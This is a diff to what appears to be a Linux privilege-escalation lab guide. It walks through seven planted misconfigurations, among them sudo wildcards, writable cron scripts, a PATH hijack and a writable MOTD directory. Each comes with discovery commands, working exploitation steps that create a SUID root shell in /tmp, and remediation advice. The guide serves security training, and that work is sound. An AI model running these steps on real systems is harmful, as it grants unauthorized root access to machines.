@@ -93,27 +93,221 @@ To leave evidence in a file instead of a shell, use the fire-and-forget payload 
 ```
 ls -la /tmp/pwned_1 /tmp/rootshell
 ```
+**Submit a screenshot showing the command and last output of: `ss -plunt` 
+The last line of the output must show that you are root and your hostname is in the screenshot.**
+
+
+### Remediation
+Never make root-owned scripts writable by others: scripts should be `0755` (owner write only), and script directories must be root-only writable (`0755`, owned by root). World-writable directories belong nowhere near anything root executes.
 
 # V2 - sudo NOPASSWD Wildcard Command (find)
+The misconfiguration: `/etc/sudoers.d/lab-find` grants group `lab` passwordless sudo for a pattern:
+```
+%lab ALL=(ALL) NOPASSWD: /usr/bin/find /opt/lab/tools/*
+```
+`%lab` = the group lab<br>
+`ALL` = on any host<br>
+`(ALL)` = as any target user<br>
+`NOPASSWD` = no password<br>
+The rest is the only command line supposedly allowed.
 
+## Discovery
+```
+sudo -l
+```
+`sudo -l` - lists what you may run with `sudo`.
+
+Expected Output:
+```
+(ALL) NOPASSWD: /usr/bin/find /opt/lab/tools/*
+```
+The alarm bell is `*`: it matches any arguments at all - including `-exec /bin/bash -p \;`.
+
+## Exploitation
+```
+sudo find /opt/lab/tools/ -exec /bin/bash -p \;
+id
+```
+* `sudo find ...` - runs `find` as root, which the rule allows
+* `-exec /bin/bash -p \;` - for each item found, run the command given. That command is `/bin/bash -p` - a root shell that keeps its privileged euid
+* `\;` - tells -exec where the command ends.
+
+## Proof
+Inside the new shell, id prints uid=0(root).<br>
+
+## Remediation 
+No wildcards in sudoers command lists. Allow exact binaries with fixed arguments, or a reviewed wrapper script that runs the one thing users need. `sudo -l` is the first step in any enumeration.
 
 # V3 - World-Writable Root Cron Script
+The misconfiguration: `opt/lab/scripts/rotate.sh` is mode `0777` and is run by root every 5 minutes via `/etc/cron.d/lab-rotate`.
+
+## Discovery
+```
+ls -la /opt/lab/scripts/rotate.sh
+cat /etc/cron.d/lab-rotate
+find / -perm -0002 -type f 2>/dev/null | grep -v -E '^/(proc|sys|dev|run|tmp|var/tmp)'
+```
+* `-perm -0002` matches files with the "other write" bit set (world-writable).
+* `grep -v -E '^/(proc|sys|dev|run|tmp|var/tmp)'` hides expected noisy paths (`-v` inverts the match, `-E` enables extended regex, `^` anchors to line start)
+
+## Exploitation
+```
+cat > /opt/lab/scripts/rotate.sh <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+EOF
+```
+the cron line is */5 * * * *, so root runs your code at the next 5-minute boundary, then:
+```
+/tmp/rootshell -p 
+id
+```
+
+## Proof
+The output of the script you created, /tmp/rootshell -p, id, and your hostname:<br>
+[SCREENSHOT]
+
+## Remediation
+Root-run scripts must be owned by root and mode `0755`. Audit cron-referenced files for their modes regularly; a world-writable file referenced from `/etc/cron.d/` is an incident, not a finding.
 
 # V4 - Missing Binary on a Writable Path
+**The misconfiguration**: `/etc/cron.d/lab-agent` runs `/opt/lab/bin/agent`, which does not exist, inside the world-writable `/opt/lab/bin`.
+
+**Weakness exploited**: Cron runs whatever is at that path, as root, regardless of who created it. A dangling reference in a location attackers control is an invitation to plant the binary.
+
+## Discovery 
+```
+cat /etc/cron.d/lab-agent
+ls -la /opt/lab/bin/agent
+ls -ld /opt/lab/bin
+```
+* `ls -la /opt/lab/bin/agent` returning No such file or directory is the finding.
+* `ls -ld` shows the directory's own attributes `(-d)` rather than its contents; `drwxrwxrwx` means you can create files there.
+
+## Exploitation
+```
+cat > /opt/lab/bin/agent <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+EOF
+chmod +x /opt/lab/bin/agent
+```
+
+`chmod +x` is required because a new file has no execute bit and cron will not run a non-executable file. Wait up to 5 minutes, then:
+```
+/tmp/rootshell -p
+id
+```
+
+## Proof 
+Output of the agent script you created, `/tmp/rootshell -p`, `id`, and your hostname.<br>
+[SCREENSHOT]
+
+## Remediation
+Every binary referenced by cron must live in a root-only-writable directory. Monitor for schedule entries that reference missing files.
 
 # V5 - Root PATH Hijack (profile.d)
+**Misconfiguration:** `/etc/profile.d/lab-path.sh` prepends the world-writable `/opt/lab/bin` to login-shell PATH:
+```
+export PATH="/opt/lab/bin:$PATH"
+```
+## Discovery
+```
+cat /etc/profile.d/lab-path.sh
+echo $PATH
+ls -ld /opt/lab/bin
+```
+* `cat /etc/profile.d/lab-path.sh` - files in `/etc/profile.d/` run at every login, so their contents define the shared environment.
+* `echo $PATH` - shows the search order for your shell: `/opt/lab/bin` first, then the standard directories.
+* `ls -ld /opt/lab/bin` - confirms you can create files in that first-searched directory.
+
+## Exploitation
+```
+cat > /opt/lab/bin/ls <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+exec /usr/bin/ls "$@"
+EOF
+chmod +x /opt/lab/bin/ls
+```
+* `exec /usr/bin/ls "$@"` - `exec` replaces this script with the real `/usr/bin/ls`. `"$@"` passes along every argument the user typed.
+* `chmod +x /opt/lab/bin/ls` - `chmod +x` needed because a newly created file is not executable.
+
+The payload fires the next time root starts a login shell - for example `su -`, `bash -l`, or a new SSH session as root - because that is when `/etc/profile.d/lab-path.sh` is applied and any bare `ls` resolves to your file:
+
+```
+ls -la /tmp/rootshell
+/tmp/rootshell -p
+id
+```
+
+## Proof
+
+The output of the planted script in `/opt/lab/bin/`, `/tmp/rootshell -p`, `id`, and your hostname.<br>
+[SCREENSHOT]
+
+## Remediation
+PATH for privileged shells must contain only trusted, root-owned directories. sudo does this for you via secure_path in sudoers; /etc/profile.d must be audited the same way. World-writable directories must never appear in any PATH that root inherits.
+
+
 
 # V6 - World-Writable MOTD Directory
+**Misconfiguration**: `/etc/update-motd.d/` is mode `0777`.
+
+**Weakness exploited:** `pam_motd` rebuilds the login banner at every SSH login by running the scripts in this directory as root. A writable directory lets you add your own script, which then runs as root on every login until removed.
+
+## Discovery
+```
+ls -ld /etc/update-motd.d/
+ls -la /etc/update-motd.d/
+```
+Number prefixes (`00-`, `10-`, `90-`) set run order; a `99-` name runs last.
+
+## Exploitation
+### Drop the script into the MOTD directory.
+```
+cat > /etc/update-motd.d/99-lab-pwn <<'EOF'
+#!/bin/bash
+cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
+EOF
+chmod +x /etc/update-motd.d/99-lab-pwn
+```
+### Trigger the next SSH login: Log in again
+```
+ssh -p 10001 bthomas@192.168.3.205
+ls -la /tmp/rootshell
+/tmp/rootshell -p
+id
+```
+
+## Proof
+One image showing the planted script output, the SSH login, `ls -la /tmp/rootshell`, `/tmp/rootshell -p`, `id`, and your hostname.<br>
+[SCREENSHOT]
+
+## Cleanup
+Implant survives every login until removed:
+```
+rm /etc/update-motd.d/99-lab-pwn
+```
+
+## Remediation
+`/etc/update-motd.d` must be `root:root 0755`. Anything else turns every login into a root execution event for all users.
 
 # V7 - SUID Python Binary
+**Misconfiguration:** `/opt/lab/bin/python3` is a full copy of Python 3.10 with the SUID bit set, owned by root.
+
+**Weakness exploited:** SUID makes a program run with its owner's privileges. A general-purpose interpreter can open files and run commands, so a SUID Python is effectively a root shell. Legitimate SUID tools like `sudo` are written to drop privileges; interpreters are not.
+
+
+
 
 # Exploitation Summary 
 | # | Vector | Discovery shortcut | Exploitation in one line | Wait |
 | -- | -- | -- | -- | -- |
-| V1 | Writable dir + root cron | cat /etc/cron.d/lab-backup | overwrite backup.sh | ≤5 min |
-| V2 | sudo NOPASSWD find | sudo -l | sudo find … -exec /bin/bash -p \; | none | 
-| V3 | Writable cron script | find … -perm -0002 | overwrite rotate.sh | ≤5 min | 
-| V4 | Missing cron binary | cron refs nonexistent file | plant /opt/lab/bin/agent | ≤5 min |
-| V5 | Root PATH hijack | cat /etc/profile.d/lab-path.sh | plant /opt/lab/bin/ls | next root login shell |
-| V6 | Writable MOTD dir | ls -ld /etc/update-motd.d | drop 99-lab-pwn script | next SSH login | 
+| V1 | Writable dir + root cron | `cat /etc/cron.d/lab-backup` | overwrite backup.sh | ≤5 min |
+| V2 | sudo NOPASSWD find | `sudo -l` | sudo find … -exec /bin/bash -p \; | none | 
+| V3 | Writable cron script | `find … -perm -0002` | overwrite rotate.sh | ≤5 min | 
+| V4 | Missing cron binary | `cron refs nonexistent file` | plant /opt/lab/bin/agent | ≤5 min |
+| V5 | Root PATH hijack | `cat /etc/profile.d/lab-path.sh` | plant /opt/lab/bin/ls | next root login shell |
+| V6 | Writable MOTD dir | `ls -ld /etc/update-motd.d` | drop 99-lab-pwn script | next SSH login | 
 | V7 | SUID Python | find / -perm -4000 | python3 -c 'os.setuid(0);…' | none | 
